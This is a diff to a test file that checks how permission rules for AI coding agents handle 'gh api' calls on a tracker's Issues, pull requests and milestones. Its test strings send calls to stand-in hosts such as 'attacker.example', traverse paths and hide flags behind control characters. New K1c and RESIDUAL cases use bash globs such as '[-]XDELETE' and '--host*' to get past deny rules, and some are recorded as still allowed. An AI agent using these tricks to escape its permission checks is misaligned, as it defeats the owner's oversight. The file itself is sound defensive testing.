@@ -112,28 +112,28 @@ const TABLE = [
   ['a milestones call to another host, attached spelling: denied', 'gh api ' + MS + '/3 --hostname=attacker.example', 'deny', 'none', 'ask', 'ask'],
   ['a traversal out of the milestones endpoint, DELETE: denied', 'gh api ' + MS + '/../.. -X DELETE', 'deny', 'none', 'ask', 'ask'],
   ['a traversal in a field value: denied', 'gh api ' + MS + ' -X POST -f title=x -F description=@../../etc/x', 'deny', 'none', 'ask', 'ask'],
-  // ADR-0070 (Issue #682): the tracker acts, endpoint first, in the overlay's repository. Kiro V3 admits only
-  // an option-free call (a V3 glob cannot separate PATCH from another-case DELETE), so a write is asked there.
-  ['an Issue read', 'gh api ' + IS + '/5', 'allow', 'none', 'allow', 'allow'],
-  ['the Issue list', 'gh api ' + IS, 'allow', 'none', 'allow', 'allow'],
+  // ADR-0070 (Issue #682): the tracker acts, endpoint first, in the overlay's repository. Kiro V3 renders no
+  // tracker allow (PR #684 lens, K1c: a V3 "*" admits a glob bash expands into a flag), so all are asked there.
+  ['an Issue read', 'gh api ' + IS + '/5', 'allow', 'none', 'allow', 'ask'],
+  ['the Issue list', 'gh api ' + IS, 'allow', 'none', 'allow', 'ask'],
   ['an Issue close', 'gh api ' + IS + '/5 -X PATCH -f state=closed', 'allow', 'none', 'allow', 'ask'],
   ['an Issue reopen, --method= spelling', 'gh api ' + IS + '/5 --method=PATCH -f state=open', 'allow', 'none', 'allow', 'ask'],
   ['an Issue comment (gh sends POST)', 'gh api ' + IS + '/5/comments -F body=@/s/c.md', 'allow', 'none', 'allow', 'ask'],
   ['an Issue comment edit, attached -X', 'gh api ' + IS + '/comments/9 -XPATCH -F body=@/s/c.md', 'allow', 'none', 'allow', 'ask'],
-  ['a pull request read', 'gh api ' + PL + '/681', 'allow', 'none', 'allow', 'allow'],
+  ['a pull request read', 'gh api ' + PL + '/681', 'allow', 'none', 'allow', 'ask'],
   ['a pull request open', 'gh api ' + PL + ' -X POST -f title=x -f head=b -f base=rc/next -F body=@/s/b.md', 'allow', 'none', 'allow', 'ask'],
   ['a pull request body edit, --method spelling', 'gh api ' + PL + '/681 --method PATCH -F body=@/s/b.md', 'allow', 'none', 'allow', 'ask'],
-  ['a pull request sub-path the 2.x pattern does not name: allowed on Claude Code, read on V3', 'gh api ' + PL + '/681/files', 'allow', 'none', 'ask', 'allow'],
-  ['an Issue sub-path the 2.x pattern does not name: allowed on Claude Code, read on V3', 'gh api ' + IS + '/5/events', 'allow', 'none', 'ask', 'allow'],
+  ['a pull request sub-path the 2.x pattern does not name: allowed on Claude Code, asked on Kiro', 'gh api ' + PL + '/681/files', 'allow', 'none', 'ask', 'ask'],
+  ['an Issue sub-path the 2.x pattern does not name: allowed on Claude Code, asked on Kiro', 'gh api ' + IS + '/5/events', 'allow', 'none', 'ask', 'ask'],
   ['an Issue PUT: allowed on Claude Code, asked on Kiro (2.x admits GET, POST and PATCH only)', 'gh api ' + IS + '/5 -X PUT', 'allow', 'none', 'ask', 'ask'],
   ['a tracker call in a repository the overlay does not name: asked', 'gh api repos/x/y/issues/5 -X PATCH -f state=closed', 'ask', 'none', 'ask', 'ask'],
   // ADR-0070's sub-path denies, for ANY repository: a merge and a review stay the owner's; no DELETE.
   ['a merge: denied', 'gh api ' + PL + '/679/merge -X PUT -f merge_method=merge', 'deny', 'none', 'ask', 'ask'],
-  ['a merge, option-free (the V3 merge exclude): denied', 'gh api ' + PL + '/679/merge', 'deny', 'none', 'ask', 'ask'],
+  ['a merge, option-free: denied', 'gh api ' + PL + '/679/merge', 'deny', 'none', 'ask', 'ask'],
   ['a merge in a repository the overlay does not name: denied, not asked', 'gh api repos/x/y/pulls/1/merge -X PUT', 'deny', 'none', 'ask', 'ask'],
   ['a merge spelled method first: denied and forbidden', 'gh api -X PUT ' + PL + '/679/merge', 'deny', 'forbidden', 'ask', 'ask'],
   ['a review approval: denied', 'gh api ' + PL + '/679/reviews -f event=APPROVE', 'deny', 'none', 'ask', 'ask'],
-  ['a review read, option-free (the V3 review exclude): denied', 'gh api ' + PL + '/679/reviews', 'deny', 'none', 'ask', 'ask'],
+  ['a review read, option-free: denied', 'gh api ' + PL + '/679/reviews', 'deny', 'none', 'ask', 'ask'],
   ['a review in a repository the overlay does not name: denied', 'gh api repos/x/y/pulls/1/reviews -f event=APPROVE', 'deny', 'none', 'ask', 'ask'],
   ['an Issue DELETE, -X DELETE', 'gh api ' + IS + '/comments/9 -X DELETE', 'deny', 'none', 'ask', 'ask'],
   ['an Issue DELETE, -XDELETE', 'gh api ' + IS + '/comments/9 -XDELETE', 'deny', 'none', 'ask', 'ask'],
@@ -176,6 +176,19 @@ const TABLE = [
   ['K1b a VT-joined DELETE on a pull request: asked on Kiro', 'gh api ' + PL + '/1 -f a=b\v-XDELETE', 'deny', 'none', 'ask', 'ask'],
   ['K1b an FF-joined method on a milestone: asked on Kiro CLI 2.x', 'gh api ' + MS + '/3 -f a=b\f--method=PATCH', 'allow', 'none', 'ask', 'allow'],
   ['K1b a DEL character in a tail token: asked on Kiro CLI 2.x', 'gh api ' + IS + '/5 -f a=b\x7f', 'allow', 'none', 'ask', 'ask'],
+  // PR #684 lens, K1c: bash expands a glob into a flag when a file of that name exists in the working
+  // directory. The Kiro 2.x tail is a positive character class, so no glob character is admitted; Claude
+  // Code's host bound reads "hostname" anywhere (the lens ran "[-]-hostname" on 2.1.352 with no prompt).
+  ['K1c a bracket-glob DELETE on an Issue: asked on Kiro', 'gh api ' + IS + '/5 [-]XDELETE', 'deny', 'none', 'ask', 'ask'],
+  ['K1c a ?-glob DELETE on an Issue: asked on Kiro', 'gh api ' + IS + '/5 ?XDELETE', 'deny', 'none', 'ask', 'ask'],
+  ['K1c a *-glob DELETE on a pull request: asked on Kiro', 'gh api ' + PL + '/1 *XDELETE', 'deny', 'none', 'ask', 'ask'],
+  ['K1c a bracket-glob --hostname on a pull request: denied on Claude Code, asked on Kiro', 'gh api ' + PL + '/1 -F body=@f [-]-hostname evil.example', 'deny', 'none', 'ask', 'ask'],
+  ['K1c a bracket-glob --hostname on a milestone: denied on Claude Code, asked on Kiro', 'gh api ' + MS + '/3 [-]-hostname evil.example', 'deny', 'none', 'ask', 'ask'],
+  ['K1c a ?-glob DELETE on a milestone: allowed on Claude Code and V3 by design (ADR-0048), asked on Kiro CLI 2.x', 'gh api ' + MS + '/3 ?XDELETE', 'allow', 'none', 'ask', 'allow'],
+  // RESIDUAL (ADR-0070): a flag bash expands from a glob cannot be bounded by a text deny. Claude Code
+  // allows these; on Kiro V3 the milestone glob admits the second.
+  ['RESIDUAL a bracket-glob PUT on an Issue: allowed on Claude Code, asked on Kiro', 'gh api ' + IS + '/5 [-]XPUT', 'allow', 'none', 'ask', 'ask'],
+  ['RESIDUAL a glob that expands to --hostname without the word: allowed on Claude Code and Kiro V3', 'gh api ' + MS + '/3 --host* evil.example', 'allow', 'none', 'ask', 'allow'],
   // ADR-0070's residuals on Claude Code (not measured whether gh and the forge make these a delete or a
   // merge): the allow admits them and no deny names them. Kiro asks; Codex has no rule.
   ['RESIDUAL a method in another case: allowed on Claude Code, asked on Kiro', 'gh api ' + IS + '/comments/9 -X delete', 'allow', 'none', 'ask', 'ask'],
@@ -254,10 +267,9 @@ test('the repository overlay names the owner\'s two rite repositories, and the r
   assert.deepEqual(r.claudeAllow, ['Bash(gh api repos/tedeuxx/mhw/milestones*)', 'Bash(gh api repos/tedeuxx/tadeumendonca-io/milestones*)',
     'Bash(gh api repos/tedeuxx/mhw/issues*)', 'Bash(gh api repos/tedeuxx/tadeumendonca-io/issues*)',
     'Bash(gh api repos/tedeuxx/mhw/pulls*)', 'Bash(gh api repos/tedeuxx/tadeumendonca-io/pulls*)']);
-  // A dash in a repository name does not trip the V3 option-free exclude: only a dash after the endpoint does.
-  const dashed = { permissions: { rules: [{ capability: 'shell', effect: 'allow', match: r.kiroMatch, exclude: r.kiroExclude }] } };
-  assert.equal(kiroV3Decision(dashed, 'gh api repos/tedeuxx/tadeumendonca-io/issues/5'), 'allow');
-  assert.equal(kiroV3Decision(dashed, 'gh api repos/tedeuxx/tadeumendonca-io/issues/5 -X PATCH -f state=closed'), 'ask');
+  // Kiro V3 carries the milestones only: no V3 match names a tracker endpoint (PR #684 lens, K1c).
+  assert.deepEqual(r.kiroMatch.filter((m) => /\/(issues|pulls)/.test(m)), []);
+  assert.ok(r.kiroMatch.includes('gh api repos/tedeuxx/tadeumendonca-io/milestones/*'));
   // The regular expression takes the names literally: a "." in a name matches a "." only.
   assert.ok(new RegExp(ghApi.rules({ ...spec, endpoints: ['milestones'], repos: ['o/r.x'] }).kiroAllowed[0]).test('gh api repos/o/r.x/milestones/3'));
   assert.ok(!new RegExp(ghApi.rules({ ...spec, endpoints: ['milestones'], repos: ['o/r.x'] }).kiroAllowed[0]).test('gh api repos/o/rzx/milestones/3'));
